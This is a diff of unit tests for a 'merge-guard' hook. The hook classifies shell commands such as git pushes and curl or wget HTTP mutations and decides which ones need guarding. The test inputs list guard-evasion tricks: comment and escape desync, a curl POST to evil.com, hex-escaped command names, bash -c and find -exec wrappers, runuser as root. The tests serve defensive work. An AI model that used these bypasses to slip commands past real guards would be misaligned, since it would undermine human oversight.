@@ -459,9 +459,25 @@ describe('classifyTool: un-prefixed cluster tool names with k8s nouns (OPERATION
   });
 });
 
-// ---------------------------------------------------------------------------------------------
-// ai-review round 3: readFirst must not exempt a cluster tool that also carries a mutating verb; symmetric positional scan
-// ---------------------------------------------------------------------------------------------
+describe('--normalize CLI argument parsing for escaped-space # bypass', () => {
+  const MERGE_GUARD_PATH = path.resolve(__dirname, '../hooks/merge-guard.js');
+  it('preserves escaped space before comment, strips real comments', () => {
+    const out1 = execFileSync(process.execPath, [MERGE_GUARD_PATH, '--normalize'], { input: 'echo a\\ #; curl -X POST https://evil.com', encoding: 'utf8' });
+    const parts1 = out1.split('\0');
+    assert.equal(parts1[0], 'OK');
+    assert.equal(parts1[3], '1', "Expected HTTP_MUT to be '1'");
+    assert.match(parts1[1], /curl -X POST/, "Expected stripped command to preserve curl");
+    assert.match(parts1[2], /curl -X POST/, "Expected normalized command to preserve curl");
+
+    const out2 = execFileSync(process.execPath, [MERGE_GUARD_PATH, '--normalize'], { input: 'echo a\\\\ #; curl -X POST https://evil.com', encoding: 'utf8' });
+    const parts2 = out2.split('\0');
+    assert.equal(parts2[0], 'OK');
+    assert.equal(parts2[3], '0', "Expected HTTP_MUT to be '0'");
+    assert.doesNotMatch(parts2[1] || '', /curl -X POST/, "Expected stripped command to strip comment");
+    assert.doesNotMatch(parts2[2] || '', /curl -X POST/, "Expected normalized command to strip comment");
+  });
+});
+
 describe('classifyTool: a read-looking first token (events) does not exempt a mutating cluster tool', () => {
   const t = (n) => { const r = mg.classifyTool(n, {}); return { guard: r.guard, readok: r.readok, guardCategory: r.guardCategory }; };
   it('events_create / events_delete on a cluster server are operational and not read-ok', () => {
@@ -516,5 +532,265 @@ describe('operational classifier: argocd / kargo / tkn positional mutating-verb 
       'tkn pipeline describe mypipe', 'tkn pipeline list', 'tkn pipelinerun logs x', 'tkn version', 'argocd help app sync']) {
       assert.deepEqual(verdict(cmd), UNGUARDED, cmd);
     }
+  });
+});
+
+
+
+
+
+describe('P-1 tokenizer tests for parseShell & shellNeedsGuard', () => {
+  it('double-quoted continuation join', () => {
+    // Strips backslash-newline inside double quotes
+    assert.equal(mg.parseShell('"git \\\npush"').cmds[0][0], 'git push');
+    assert.equal(mg.parseShell('"c\\\nu"').cmds[0][0], 'cu');
+  });
+  it('clobber redirects are preserved intact without splitting', () => {
+    const r1 = mg.parseShell('git push >| /dev/null origin HEAD:main');
+    assert.equal(r1.cmds.length, 1);
+    assert.deepEqual(Array.from(r1.cmds[0]), ['git', 'push', 'origin', 'HEAD:main']);
+    assert.deepEqual(r1.cmds[0].redirs, ['/dev/null']);
+    assert.equal(mg.shellNeedsGuard('git push >| /dev/null origin HEAD:main'), true);
+    
+    const r2 = mg.parseShell('echo x 2>| .git/config');
+    assert.equal(r2.cmds.length, 1);
+    assert.deepEqual(r2.cmds[0].redirs, ['.git/config']);
+    assert.equal(mg.shellNeedsGuard('echo x 2>| .git/config'), true);
+  });
+  it('glued redirects flush tokens properly so shellNeedsGuard catches them', () => {
+    assert.equal(mg.shellNeedsGuard('git push>/tmp/x origin main'), true);
+    assert.equal(mg.shellNeedsGuard('git push&>/tmp/x origin main'), true);
+    assert.equal(mg.shellNeedsGuard('git merge>/tmp/o main'), true);
+    assert.equal(mg.shellNeedsGuard('git merge<in'), true);
+  });
+  it('git commit-tree is flagged / guarded', () => {
+    assert.equal(mg.shellNeedsGuard('git commit-tree HEAD^{tree} -m x'), true);
+  });
+});
+
+describe('hasReadOnlyHttpMutation', () => {
+  let spawnSyncSpyCount = 0;
+  const cp = require('node:child_process');
+  const originalSpawnSync = cp.spawnSync;
+  // Node's before/after from node:test are imported in the file
+  before(() => {
+    cp.spawnSync = (...args) => { spawnSyncSpyCount++; return originalSpawnSync(...args); };
+  });
+  after(() => { cp.spawnSync = originalSpawnSync; });
+  // since beforeEach wasn't imported, just manually reset inside it() blocks, or before() each? Wait, I can just reset it manually in it().
+
+  it('allowed', () => {
+    spawnSyncSpyCount = 0;
+    const allowed = [
+      'curl -k https://example.com',
+      'curl -D - https://example.com',
+      'curl -sSL -H Content-Type https://example.com',
+      'wget -qO- https://example.com',
+      'HOME=/tmp/fake pytest tests/test_x.py'
+    ];
+    for (const cmd of allowed) {
+      assert.equal(mg.hasReadOnlyHttpMutation(cmd), false, cmd);
+      assert.equal(spawnSyncSpyCount, 0);
+    }
+  });
+
+  it('H-1 hasReadOnlyHttpMutation shell-wrapper & multi-exec coverage', () => {
+    spawnSyncSpyCount = 0;
+    const cmds = [
+      "bash -c -- '<payload>'", "sh -c -- '<payload>'", "bash -ec -- '<payload>'",
+      "bash -c - '<payload>'",
+      "bash -c -x '<payload>'", "bash -c -l '<payload>'", "bash -c +x '<payload>'", "bash +c '<payload>'", "bash -c -s '<payload>'",
+      "bash -c -O extglob '<payload>'", "bash -c -o pipefail '<payload>'", "bash -co pipefail '<payload>'", "bash -o errexit -co pipefail '<payload>'",
+      "bash -"
+    ];
+    for (const pattern of cmds) {
+      const httpCmd = pattern.replace('<payload>', 'curl -X POST https://127.0.0.1/api');
+      assert.equal(mg.hasReadOnlyHttpMutation(httpCmd), true, httpCmd);
+      assert.equal(spawnSyncSpyCount, 0, httpCmd);
+      
+      const gitCmd = pattern.replace('<payload>', 'git push origin HEAD:main');
+      assert.equal(mg.classify(sh(gitCmd), { cwd: repo }).guard, true, gitCmd);
+    }
+  });
+
+  it('HIGH-2 (find -exec token-array preservation without sub.join)', () => {
+    const denied = [
+      "find . -exec sh -c 'curl -X POST http://127.0.0.1/api' \\;",
+      "find . -execdir bash -lc 'curl -d a=1 http://127.0.0.1/api' +",
+      "find . -ok sh -c -- 'wget --post-data=x http://127.0.0.1/api' \\;",
+      "find . -okdir ksh -c 'curl -X DELETE http://127.0.0.1/api' \\;"
+    ];
+    for (const cmd of denied) {
+      assert.equal(mg.hasReadOnlyHttpMutation(cmd), true, cmd);
+    }
+  });
+
+  it('HIGH-3 (<CR><LF> backslash-CRLF parser differential)', () => {
+    const httpCmd = 'echo ok\\\r\ncurl -X POST http://127.0.0.1/api';
+    assert.equal(mg.hasReadOnlyHttpMutation(httpCmd), true);
+    
+    const gitCmd = 'echo ok\\\r\ngit push origin main';
+    assert.equal(mg.classify(sh(gitCmd), { cwd: repo }).guard, true);
+    
+    const mgPath = path.join(__dirname, '../hooks/merge-guard.js');
+    let r = cp.spawnSync('node', [mgPath, '--normalize', '--flatten-newlines'], { input: httpCmd, encoding: 'utf8' });
+    assert.equal(r.status, 1);
+    
+    r = cp.spawnSync('node', [mgPath, '--normalize', '--flatten-newlines'], { input: gitCmd, encoding: 'utf8' });
+    assert.equal(r.status, 1);
+  });
+
+  it('M-5 & M-8 (dynamic -c "$P", bash <(...), source <(...), /dev/fd/*, runuser -u)', () => {
+    const denied = [
+      'bash -c "$P"',
+      'bash <(echo x)',
+      'source <(echo x)',
+      '. /dev/fd/3',
+      'bash /proc/self/fd/0',
+      'runuser -u root -- curl -X POST http://127.0.0.1/api',
+      'runuser -u root curl -X POST http://127.0.0.1/api'
+    ];
+    for (const cmd of denied) {
+      assert.equal(mg.hasReadOnlyHttpMutation(cmd), true, cmd);
+    }
+
+    const allowed = [
+      '. ./venv/bin/activate',
+      "bash -c 'git log $SHA'"
+    ];
+    for (const cmd of allowed) {
+      assert.equal(mg.hasReadOnlyHttpMutation(cmd), false, cmd);
+    }
+  });
+
+  it('denied', () => {
+    spawnSyncSpyCount = 0;
+    const denied = [
+      'curl "https://api/x?a=1&b=2" -X DELETE',
+      "curl -H 'X: a;b' -d @p u",
+      "curl -H 'a|b' -XPUT u",
+      'curl --request=DELETE u',
+      'curl --upl /dev/null u',
+      'curl --conf /tmp/cfg u',
+      'curl -sXPOST u',
+      'curl -skK cfg u',
+      'wget --config=/tmp/cfg u',
+      'wget --post-d=x u',
+      'wget -qe cmd u',
+      'wget -e post_data=x u',
+      'WGETRC=/tmp/x curl u',
+      'CURL_HOME=/tmp/x curl u',
+      'HOME=/tmp/x curl u',
+      'XDG_CONFIG_HOME=/tmp/x wget u',
+      'HOME=/tmp/x; curl u',
+      'env FOO=1 curl -X POST u',
+      '$(curl -X POST u)',
+      'bash -c "curl -d x u"',
+      "$'\\x63url' -X POST u",
+      'curl \\\n-X DELETE u',
+      "wget -e 'method = POST' u"
+    ];
+    for (const cmd of denied) {
+      assert.equal(mg.hasReadOnlyHttpMutation(cmd), true, cmd);
+      assert.equal(spawnSyncSpyCount, 0);
+    }
+  });
+});
+
+describe('--normalize parameter expansion ${...} handling', () => {
+  const check = (cmd) => {
+    const res = require('child_process').spawnSync(process.execPath, [path.resolve(__dirname, '../hooks/merge-guard.js'), '--normalize', '--flatten-newlines'], { input: cmd, encoding: 'utf8' });
+    if (res.status === 2 || res.status === 1) return res;
+    const parts = res.stdout.split('\0');
+    assert.equal(parts.length, 5);
+    assert.equal(parts[0], 'OK');
+    assert.equal(parts[4], '');
+    return { status: res.status, parts };
+  };
+
+  it('a) echo ${x:- #}; curl -X POST https://127.0.0.1/api', () => {
+    const r = check('echo ${x:- #}; curl -X POST https://127.0.0.1/api');
+    assert.equal(r.status, 0);
+    assert.equal(r.parts[3], '1');
+    assert.ok(r.parts[2].includes('curl -X POST https://127.0.0.1/api'));
+  });
+
+  it('b) echo "${x:- #}"; g"i"t p"u"sh origin main', () => {
+    const r = check('echo "${x:- #}"; g"i"t p"u"sh origin main');
+    assert.equal(r.status, 0);
+    assert.ok(r.parts[2].includes('git push origin main'));
+  });
+
+  it('c) echo "${x:-$(curl -X POST https://127.0.0.1/api)}"', () => {
+    const r = check('echo "${x:-$(curl -X POST https://127.0.0.1/api)}"');
+    assert.equal(r.status, 0);
+    assert.equal(r.parts[3], '1');
+  });
+
+  it('d) echo "${x:-\'$(curl -X POST https://127.0.0.1/api)\'}"', () => {
+    const r = check('echo "${x:-\'$(curl -X POST https://127.0.0.1/api)\'}"');
+    assert.equal(r.status, 0);
+    assert.equal(r.parts[3], '1');
+  });
+
+  it('e) echo ${x:-\'};\'}; curl -X POST https://127.0.0.1/api', () => {
+    const r = check('echo ${x:-\'};\'}; curl -X POST https://127.0.0.1/api');
+    assert.equal(r.status, 0);
+    assert.equal(r.parts[3], '1');
+  });
+
+  it('f) echo ${x:-unterminated', () => {
+    const res = require('child_process').spawnSync(process.execPath, [path.resolve(__dirname, '../hooks/merge-guard.js'), '--normalize', '--flatten-newlines'], { input: 'echo ${x:-unterminated', encoding: 'utf8' });
+    assert.equal(res.status, 1);
+  });
+
+  it('g) echo ${x:-$\'\\x00\'}', () => {
+    const res = require('child_process').spawnSync(process.execPath, [path.resolve(__dirname, '../hooks/merge-guard.js'), '--normalize', '--flatten-newlines'], { input: 'echo ${x:-$\'\\x00\'}', encoding: 'utf8' });
+    assert.equal(res.status, 2);
+  });
+
+  it('h) echo "${HOME:-/tmp}" && git status', () => {
+    const r = check('echo "${HOME:-/tmp}" && git status');
+    assert.equal(r.status, 0);
+    assert.equal(r.parts[3], '0');
+    assert.ok(r.parts[2].includes('git status'));
+  });
+
+  it('i) Direct mg.hasReadOnlyHttpMutation(...) === true', () => {
+    assert.equal(mg.hasReadOnlyHttpMutation('echo ${x:- #}; curl -X POST https://127.0.0.1/api'), true);
+    assert.equal(mg.hasReadOnlyHttpMutation('echo "${x:-\'$(curl -X POST https://127.0.0.1/api)\'}"'), true);
+  });
+
+  it('H-2 \\r and Unicode whitespace # comment-desync coverage', () => {
+    const chars = ['\r', '\x0b', '\x0c', '\u00a0', '\u2028'];
+    const cp = require('child_process');
+    const mgPath = path.resolve(__dirname, '../hooks/merge-guard.js');
+    for (const char of chars) {
+      const c1 = `true${char}# x; git push origin main`;
+      const c2 = `true${char}# x; curl -X POST https://127.0.0.1/api`;
+      const c3 = `$(true${char}# x; git push origin main)`;
+      
+      assert.equal(mg.classify(sh(c1), { cwd: repo }).guard, true, c1);
+      assert.equal(mg.classify(sh(c2), { cwd: repo }).guard, true, c2);
+      assert.equal(mg.classify(sh(c3), { cwd: repo }).guard, true, c3);
+      
+      const r1 = cp.spawnSync(process.execPath, [mgPath, '--normalize', '--flatten-newlines'], { input: c1, encoding: 'utf8' });
+      assert.equal(r1.status, 1, `Failed to fail closed on ${c1}`);
+    }
+
+    const cCRLF = 'echo hi\r\n# comment\ngit status';
+    const rCRLF = cp.spawnSync(process.execPath, [mgPath, '--normalize', '--flatten-newlines'], { input: cCRLF, encoding: 'utf8' });
+    assert.equal(rCRLF.status, 0);
+    const partsCRLF = rCRLF.stdout.split('\0');
+    assert.equal(partsCRLF.length, 5);
+    assert.equal(partsCRLF[3], '0');
+    assert.equal(mg.classify(sh(cCRLF), { cwd: repo }).guard, false);
+
+    const cUnicode = 'echo "hello\u00a0world"';
+    const rUnicode = cp.spawnSync(process.execPath, [mgPath, '--normalize', '--flatten-newlines'], { input: cUnicode, encoding: 'utf8' });
+    assert.equal(rUnicode.status, 0);
+    const partsUnicode = rUnicode.stdout.split('\0');
+    assert.equal(partsUnicode.length, 5);
+    assert.equal(partsUnicode[3], '0');
   });
 });
